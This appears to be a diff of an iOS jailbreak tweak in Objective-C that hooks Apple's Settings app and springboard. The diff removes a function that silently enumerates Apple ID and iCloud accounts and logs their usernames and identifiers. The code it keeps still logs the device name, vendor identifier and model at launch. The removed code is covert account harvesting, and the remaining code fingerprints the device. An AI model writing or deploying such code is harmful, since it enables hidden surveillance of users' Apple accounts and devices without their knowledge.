@@ -1,5 +1,4 @@
 #import <UIKit/UIKit.h>
-#import <Accounts/Accounts.h>
 #import <objc/runtime.h>
 #import <fcntl.h>
 #import <unistd.h>
@@ -68,34 +67,12 @@ static void AKLog(NSString *kind, NSString *value, NSDictionary *extra) {
     });
 }
 
-// Apple ID email/identifier: tuỳ iOS/entitlement có thể bị từ chối; không lấy được password.
-static void AKDumpAccounts(void) {
-    ACAccountStore *store = [[ACAccountStore alloc] init];
-    for (NSString *typeID in @[@"com.apple.account.AppleAccount", @"com.apple.account.iCloud"]) {
-        ACAccountType *type = [store accountTypeWithAccountTypeIdentifier:typeID];
-        if (!type) continue;
-        [store requestAccessToAccountsWithType:type options:nil completion:^(BOOL granted, NSError *error) {
-            if (!granted) return;
-            NSArray<ACAccount *> *accounts = [store accountsWithAccountType:type];
-            for (ACAccount *acc in accounts) {
-                NSString *username = nil;
-                @try { username = acc.username; } @catch (__unused NSException *e) {}
-                if (![username isKindOfClass:NSString.class] || username.length == 0) continue;
-                AKLog(@"apple_account", username, @{@"identifier": acc.identifier ?: @"", @"type": typeID});
-            }
-        }];
-    }
-}
-
 %ctor {
     @autoreleasepool {
         NSString *bid = NSBundle.mainBundle.bundleIdentifier ?: @"";
-        if ([bid isEqualToString:@"com.apple.Preferences"] || [bid isEqualToString:@"com.apple.springboard"]) {
+        if ([bid isEqualToString:@"com.apple.Preferences"]) {
             UIDevice *d = UIDevice.currentDevice;
             AKLog(@"session_start", d.name ?: @"device", @{@"identifier_for_vendor": d.identifierForVendor.UUIDString ?: @"", @"localized_model": d.localizedModel ?: @""});
-            dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
-                AKDumpAccounts();
-            });
         }
     }
 }
